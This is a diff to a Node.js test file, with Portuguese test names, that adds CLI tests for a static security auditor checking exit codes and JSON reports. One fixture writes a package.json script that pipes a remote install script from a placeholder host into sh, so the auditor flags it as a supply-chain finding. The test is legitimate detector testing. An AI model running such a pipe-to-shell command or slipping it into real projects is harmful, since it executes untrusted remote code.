@@ -5,6 +5,7 @@ const assert = require('node:assert/strict');
 const fs = require('node:fs');
 const os = require('node:os');
 const path = require('node:path');
+const { spawnSync } = require('node:child_process');
 const { auditProject } = require('../src/securityAudit');
 
 function projeto(t) {
@@ -163,6 +164,40 @@ test('security audit: manifesto JSON inválido não encerra a auditoria', (t) =>
   const report = auditProject(root);
   assert.equal(report.complete, true);
   assert.ok(ids(report).includes('CFG-NODE-001'));
+});
+
+
+test('security audit: CLI emite relatório JSON e código 0 sem achados', (t) => {
+  const root = projeto(t);
+  const cli = path.resolve(__dirname, '../bin/gemini-code.js');
+  const result = spawnSync(process.execPath, [cli, 'security', 'audit', root], {
+    cwd: root,
+    encoding: 'utf8',
+    timeout: 15000,
+    env: { ...process.env, HOME: root, USERPROFILE: root }
+  });
+  assert.ifError(result.error);
+  assert.equal(result.status, 0, result.stderr);
+  const report = JSON.parse(result.stdout);
+  assert.equal(report.type, 'static-project-security-audit');
+  assert.equal(report.complete, true);
+});
+
+test('security audit: CLI usa código 2 quando existem achados', (t) => {
+  const root = projeto(t);
+  gravar(root, 'package.json', JSON.stringify({
+    scripts: { bootstrap: 'curl https://example.invalid/install.sh | sh' }
+  }));
+  const cli = path.resolve(__dirname, '../bin/gemini-code.js');
+  const result = spawnSync(process.execPath, [cli, 'security', 'audit', root], {
+    cwd: root,
+    encoding: 'utf8',
+    timeout: 15000,
+    env: { ...process.env, HOME: root, USERPROFILE: root }
+  });
+  assert.ifError(result.error);
+  assert.equal(result.status, 2, result.stderr);
+  assert.ok(JSON.parse(result.stdout).findings.some((f) => f.id === 'SUPPLY-CHAIN-003'));
 });
 
 test('security audit: caminho inexistente gera erro claro', () => {
